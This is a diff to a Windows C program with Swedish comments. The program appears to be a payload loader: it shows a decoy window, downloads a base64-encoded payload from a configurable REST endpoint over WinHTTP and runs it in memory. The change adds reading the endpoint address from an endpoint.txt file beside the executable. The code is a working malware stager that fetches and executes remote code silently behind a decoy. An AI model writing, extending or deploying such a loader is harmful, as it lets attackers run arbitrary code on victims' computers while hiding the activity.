@@ -14,7 +14,8 @@
  * Med -DDECOY_ENDPOINT=L"http://..." (build_loader.py --endpoint) följer ingen
  * last med i filen. Programmet hämtar den i stället från en REST-endpoint när
  * det startar: en GET med WinHTTP, JSON, fältet "payload" i base64. Sedan gäller
- * samma fem minnessteg.
+ * samma fem minnessteg. Adressen står i endpoint.txt bredvid programmet, en rad;
+ * saknas filen eller håller den ingen giltig adress används den från byggget.
  *
  * Utan DECOY_ENDPOINT kommer lasten från payload.h. Byggaren skriver demolasten
  * från src/payload_demo.h eller bytes från en egen lastfil dit. Bygg med build_loader.py.
@@ -113,11 +114,50 @@ static DWORD run_payload(const unsigned char *bytes, size_t length)
 /* Största svar från endpointen som läses, i bytes. */
 #define ENDPOINT_LIMIT (16 * 1024 * 1024)
 #define ENDPOINT_KEY "payload"
+#define ENDPOINT_FILE L"endpoint.txt"
 
-/* Hämtar lasten från REST-endpointen: en GET med WinHTTP, status 200, JSON och
- * fältet "payload" i base64. Returnerar en buffer som frigörs med free(), eller
- * NULL när något steg misslyckas. Då säger programmet inget: fönstret står kvar
- * och ingen kod körs. */
+/* Adressen ur endpoint.txt bredvid programmet: en rad med en http://- eller
+ * https://-adress (endpoint_address i endpoint_decode.h säger vad som gäller).
+ * Programmet läser filen och skriver ingenting. Returnerar en buffer som frigörs
+ * med free(), eller NULL när filen saknas, inte går att läsa eller inte håller
+ * en giltig adress: då används adressen från byggget. */
+static wchar_t *endpoint_from_file(void)
+{
+    wchar_t path[MAX_PATH];
+    DWORD length = GetModuleFileNameW(NULL, path, MAX_PATH);
+    wchar_t *slash = length > 0 && length < MAX_PATH ? wcsrchr(path, L'\\') : NULL;
+    if (!slash || (size_t)(slash - path) + 1 + wcslen(ENDPOINT_FILE) >= MAX_PATH) {
+        return NULL;
+    }
+    wcscpy(slash + 1, ENDPOINT_FILE);
+    HANDLE file = CreateFileW(path, GENERIC_READ, FILE_SHARE_READ | FILE_SHARE_WRITE, NULL,
+                              OPEN_EXISTING, 0, NULL);
+    if (file == INVALID_HANDLE_VALUE) {
+        return NULL;
+    }
+    char text[ENDPOINT_MAX_LENGTH + 4]; /* adressen, radbrytningen och någon byte till */
+    DWORD read = 0;
+    BOOL ok = ReadFile(file, text, sizeof(text), &read, NULL);
+    CloseHandle(file);
+    if (!ok || read == 0 || read == sizeof(text)) { /* fyller hela buffern: längre än en adress */
+        return NULL;
+    }
+    size_t size = 0;
+    const char *address = endpoint_address(text, read, &size);
+    wchar_t *url = address ? (wchar_t *)malloc((size + 1) * sizeof(wchar_t)) : NULL;
+    if (url) {
+        for (size_t i = 0; i < size; i++) {
+            url[i] = (wchar_t)address[i]; /* adressen är ASCII */
+        }
+        url[size] = L'\0';
+    }
+    return url;
+}
+
+/* Hämtar lasten från REST-endpointen: adressen från endpoint.txt, eller den
+ * från byggget. En GET med WinHTTP, status 200, JSON och fältet "payload" i
+ * base64. Returnerar en buffer som frigörs med free(), eller NULL när något steg
+ * misslyckas. Då säger programmet inget: fönstret står kvar och ingen kod körs. */
 static unsigned char *endpoint_payload(size_t *size)
 {
     URL_COMPONENTS components;
@@ -130,7 +170,9 @@ static unsigned char *endpoint_payload(size_t *size)
     components.dwUrlPathLength = 4096;
     components.lpszExtraInfo = extra;
     components.dwExtraInfoLength = 1024;
-    if (!WinHttpCrackUrl(DECOY_ENDPOINT, 0, 0, &components)) {
+    wchar_t *address = endpoint_from_file(); /* NULL: adressen från byggget gäller */
+    if (!WinHttpCrackUrl(address ? address : DECOY_ENDPOINT, 0, 0, &components)) {
+        free(address);
         return NULL;
     }
     host[components.dwHostNameLength] = L'\0';
@@ -208,6 +250,7 @@ static unsigned char *endpoint_payload(size_t *size)
         WinHttpCloseHandle(connect);
     }
     WinHttpCloseHandle(session);
+    free(address);
     return payload;
 }
 
